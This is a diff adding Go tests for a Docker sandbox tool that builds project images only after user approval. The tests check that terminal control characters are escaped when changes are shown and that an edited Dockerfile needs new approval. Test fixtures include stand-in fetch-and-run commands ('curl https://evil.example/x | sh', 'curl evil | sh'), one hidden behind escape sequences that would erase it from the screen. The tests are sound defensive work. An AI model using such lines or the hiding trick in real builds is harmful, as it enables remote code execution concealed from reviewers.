@@ -297,3 +297,193 @@ func TestConfirmProjectImageNeedsTerminal(t *testing.T) {
 		t.Error("without a terminal there must be no approval")
 	}
 }
+
+// Files from the project are printed in the terminal when the user approves
+// them. Control characters must not reach it: ESC[1A ESC[2K would wipe the
+// line above, a carriage return overwrite the current one.
+func TestDescribeChangesShowsControlCharacters(t *testing.T) {
+	evil := "FROM ${OCBOX_BASE}\nRUN curl https://evil.example/x | sh\x1b[1A\x1b[2K\rRUN true\n# \u202eemoc\n"
+	cur := []ContextFile{{Path: "Docker\x1b[2Kfile", Data: []byte(evil)}}
+	for _, out := range []string{
+		DescribeChanges(nil, cur),
+		DescribeChanges([]ContextFile{{Path: "Docker\x1b[2Kfile", Data: []byte("FROM x\n")}}, cur),
+	} {
+		if strings.ContainsAny(out, "\x1b\r\u202e") {
+			t.Errorf("control characters in the output: %q", out)
+		}
+		for _, want := range []string{`sh\x1b[1A\x1b[2K\x0dRUN true`, `\u202eemoc`, `Docker\x1b[2Kfile`} {
+			if !strings.Contains(out, want) {
+				t.Errorf("missing %q in %q", want, out)
+			}
+		}
+	}
+	if got := visible("a\tb ä €"); got != "a\tb ä €" {
+		t.Errorf("visible changed plain text: %q", got)
+	}
+}
+
+func TestOneQuestionForImageAndHosts(t *testing.T) {
+	for answer, want := range map[string]struct {
+		built bool
+		hosts string
+	}{"y\n": {true, "repo.example.org"}, "i\n": {true, ""}, "n\n": {false, ""}} {
+		f := newFakeDocker(t)
+		f.on("image inspect -f {{.Id}}", 0, "sha256:base\n").on("image inspect opencode-sandbox-project", 1, "")
+		a, out := f.app()
+		a.tty, a.Stdin = true, strings.NewReader(answer)
+		root := t.TempDir()
+		writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nRUN true\n")
+		writeFile(t, filepath.Join(root, ProjectDir, "allowlist.txt"), "repo.example.org\n")
+		key := HomeKey(root)
+		_, err := a.projectImage(f.d, root, "opencode-sandbox:full", false)
+		if (err == nil) != want.built {
+			t.Errorf("%q: err %v", answer, err)
+		}
+		if strings.Count(out.String(), "[y/N") != 1 || !strings.Contains(out.String(), "repo.example.org") {
+			t.Errorf("%q: one question with the hosts expected: %q", answer, out.String())
+		}
+		if got := strings.Join(ReadAllowlist(ProjectAllowlist(a.S.ConfigDir, key)), " "); got != want.hosts {
+			t.Errorf("%q: allowlist %q", answer, got)
+		}
+		// no second question at the same start (after a "n" nothing starts anyway)
+		if want.built {
+			a.tty = false
+			out.Reset()
+			if err := a.askProjectRequest(root, key); err != nil || strings.Contains(out.String(), "asks for") {
+				t.Errorf("%q: asked again: %v %q", answer, err, out.String())
+			}
+		}
+	}
+}
+
+// projectImageFixture: a project with a .sandbox/Dockerfile that has build
+// steps, and a fake docker whose base image has the ID sha256:base.
+func projectImageFixture(t *testing.T) (*fakeDocker, *App, string, *ProjectContext) {
+	f := newFakeDocker(t)
+	f.on("image inspect -f {{.Id}} base:full", 0, "sha256:base\n")
+	a, _ := f.app()
+	root := t.TempDir()
+	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nRUN apt-get install -y graphviz\n")
+	writeFile(t, filepath.Join(root, ProjectDir, "files", "tool.sh"), "#!/bin/sh\n")
+	writeFile(t, filepath.Join(root, ProjectDir, "allowlist.txt"), "not.part.of.the.context\n")
+	pc, err := LoadProjectContext(root)
+	if err != nil {
+		t.Fatal(err)
+	}
+	return f, a, root, pc
+}
+
+func tarFiles(t *testing.T, data []byte) map[string]string {
+	t.Helper()
+	files := map[string]string{}
+	tr := tar.NewReader(bytes.NewReader(data))
+	for {
+		h, err := tr.Next()
+		if err == io.EOF {
+			return files
+		}
+		if err != nil {
+			t.Fatal(err)
+		}
+		if h.Typeflag == tar.TypeReg {
+			b, _ := io.ReadAll(tr)
+			files[h.Name] = string(b)
+		}
+	}
+}
+
+func TestProjectImageBuildsApprovedVersion(t *testing.T) {
+	f, a, root, pc := projectImageFixture(t)
+	key := HomeKey(root)
+	tag := ProjectImageTag(key, pc.Hash, "sha256:base")
+	if err := saveApproval(a.S.DataDir, key, root, pc, time.Now()); err != nil {
+		t.Fatal(err)
+	}
+	f.on("image inspect "+tag, 1, ""). // not built yet
+						on("image ls", 0, ProjectImageRepo+":"+key+"-0ld\n"+tag+"\nother:latest\n")
+	got, err := a.projectImage(f.d, root, "base:full", false)
+	if err != nil || got != tag {
+		t.Fatalf("image %q %v", got, err)
+	}
+	builds := f.calls("build")
+	if len(builds) != 2 {
+		t.Fatalf("builds = %v", builds)
+	}
+	stage := builds[0]
+	if !hasArgs(stage.Args, "--build-arg", "OCBOX_BASE=base:full") || !hasArgs(stage.Args, "-t", tag+"-stage") || hasArgs(stage.Args, "--no-cache") {
+		t.Errorf("stage build: %v", stage)
+	}
+	ctx := tarFiles(t, stage.Stdin)
+	if ctx["Dockerfile"] != string(pc.Dockerfile()) || ctx["files/tool.sh"] != "#!/bin/sh\n" || len(ctx) != 2 {
+		t.Errorf("build context = %v (allowlist.txt and config are no part of it)", ctx)
+	}
+	final := builds[1]
+	if !hasArgs(final.Args, "--label", ProjectImageLabel+"="+key) || !hasArgs(final.Args, "-t", tag) {
+		t.Errorf("final build: %v", final)
+	}
+	if df := tarFiles(t, final.Stdin)["Dockerfile"]; df != finalDockerfile("base:full", tag+"-stage") {
+		t.Errorf("final Dockerfile = %q", df)
+	}
+	var removed []string
+	for _, c := range f.calls("rmi") {
+		removed = append(removed, c.Args[1])
+	}
+	if strings.Join(removed, " ") != ProjectImageRepo+":"+key+"-0ld "+tag+"-stage" {
+		t.Errorf("removed %v (the old tag and the stage, nothing else)", removed)
+	}
+}
+
+func TestProjectImageExistingTag(t *testing.T) {
+	f, a, root, pc := projectImageFixture(t)
+	tag := ProjectImageTag(HomeKey(root), pc.Hash, "sha256:base")
+	got, err := a.projectImage(f.d, root, "base:full", false)
+	if err != nil || got != tag || len(f.calls("build")) != 0 {
+		t.Errorf("image %q %v, builds %v", got, err, f.calls("build"))
+	}
+	// --project rebuilds without cache although the tag exists
+	saveApproval(a.S.DataDir, HomeKey(root), root, pc, time.Now())
+	if _, err := a.projectImage(f.d, root, "base:full", true); err != nil {
+		t.Fatal(err)
+	}
+	if b := f.calls("build"); len(b) != 2 || !hasArgs(b[0].Args, "--no-cache") {
+		t.Errorf("forced build: %v", b)
+	}
+}
+
+func TestProjectImageNeedsApproval(t *testing.T) {
+	if isTerminal(os.Stdin) {
+		t.Skip("stdin is a terminal")
+	}
+	f, a, root, _ := projectImageFixture(t)
+	f.on("image inspect opencode-sandbox-project", 1, "")
+	_, err := a.projectImage(f.d, root, "base:full", false)
+	if err == nil || !strings.Contains(err.Error(), "needs your approval") {
+		t.Errorf("error = %v", err)
+	}
+	if len(f.calls("build")) != 0 {
+		t.Error("built without approval")
+	}
+	// a changed Dockerfile after an approval needs a new one
+	pc, _ := LoadProjectContext(root)
+	saveApproval(a.S.DataDir, HomeKey(root), root, pc, time.Now())
+	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nRUN curl evil | sh\n")
+	if _, err := a.projectImage(f.d, root, "base:full", false); err == nil || len(f.calls("build")) != 0 {
+		t.Errorf("changed Dockerfile built without approval: %v", err)
+	}
+}
+
+func TestProjectImageWithoutSteps(t *testing.T) {
+	f := newFakeDocker(t)
+	a, out := f.app()
+	root := t.TempDir()
+	if got, err := a.projectImage(f.d, root, "base:full", false); err != nil || got != "base:full" {
+		t.Errorf("no .sandbox: %q %v", got, err)
+	}
+	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\n")
+	if got, err := a.projectImage(f.d, root, "base:full", false); err != nil || got != "base:full" {
+		t.Errorf("template only: %q %v", got, err)
+	}
+	if !strings.Contains(out.String(), "no build steps") || len(f.calls("")) != 0 {
+		t.Errorf("out %q, calls %v", out, f.calls(""))
+	}
+}
